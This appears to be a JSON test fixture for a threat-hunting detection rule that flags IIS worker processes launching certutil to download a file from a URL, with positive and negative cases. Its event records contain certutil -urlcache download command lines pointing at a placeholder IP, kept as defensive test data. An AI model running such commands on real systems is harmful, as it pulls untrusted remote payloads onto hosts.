@@ -1,0 +1,88 @@
+{
+  "id": "TH-2026-0026",
+  "question": "Did an IIS worker directly launch Certutil with a web URL in its command line?",
+  "interpretation": "Review the IIS application pool, command line, destination, output file, and subsequent execution. This parent-child relationship can occur in approved application workflows, so verify ownership and change history before attributing it to exploitation.",
+  "window_days": 7,
+  "cases": [
+    {
+      "case": "IIS web download",
+      "events": [
+        {
+          "ActionType": "ProcessCreated",
+          "InitiatingProcessFileName": "w3wp.exe",
+          "FileName": "certutil.exe",
+          "FolderPath": "C:\\\\Windows\\\\System32",
+          "ProcessCommandLine": "certutil.exe -urlcache -f https://203.0.113.25/sample.bin C:\\\\ProgramData\\\\sample.bin",
+          "ReportId": 2601
+        }
+      ],
+      "expect": [
+        {
+          "ReportId": 2601
+        }
+      ]
+    },
+    {
+      "case": "Command shell parent",
+      "events": [
+        {
+          "ActionType": "ProcessCreated",
+          "InitiatingProcessFileName": "cmd.exe",
+          "FileName": "certutil.exe",
+          "FolderPath": "C:\\\\Windows\\\\System32",
+          "ProcessCommandLine": "certutil.exe -urlcache -f https://203.0.113.25/sample.bin C:\\\\ProgramData\\\\sample.bin",
+          "ReportId": 2602
+        }
+      ],
+      "expect": []
+    },
+    {
+      "case": "IIS hash verification",
+      "events": [
+        {
+          "ActionType": "ProcessCreated",
+          "InitiatingProcessFileName": "w3wp.exe",
+          "FileName": "certutil.exe",
+          "FolderPath": "C:\\\\Windows\\\\System32",
+          "ProcessCommandLine": "certutil.exe -hashfile C:\\\\inetpub\\\\wwwroot\\\\approved.bin SHA256",
+          "ReportId": 2603
+        }
+      ],
+      "expect": []
+    },
+    {
+      "case": "Mixed case IIS download",
+      "events": [
+        {
+          "ActionType": "ProcessCreated",
+          "InitiatingProcessFileName": "W3WP.EXE",
+          "FileName": "CERTUTIL.EXE",
+          "FolderPath": "C:\\\\Windows\\\\System32",
+          "ProcessCommandLine": "CERTUTIL.EXE -urlcache -f HTTPS://203.0.113.25/CASE.BIN C:\\\\ProgramData\\\\case.bin",
+          "ReportId": 2604
+        }
+      ],
+      "expect": [
+        {
+          "ReportId": 2604
+        }
+      ]
+    },
+    {
+      "case": "Stale IIS download",
+      "events": [
+        {
+          "ActionType": "ProcessCreated",
+          "InitiatingProcessFileName": "w3wp.exe",
+          "FileName": "certutil.exe",
+          "FolderPath": "C:\\\\Windows\\\\System32",
+          "ProcessCommandLine": "certutil.exe -urlcache -f https://203.0.113.25/old.bin C:\\\\ProgramData\\\\old.bin",
+          "ReportId": 2605,
+          "age_seconds": 604801
+        }
+      ],
+      "expect": [],
+      "sigma": "skip"
+    }
+  ]
+}
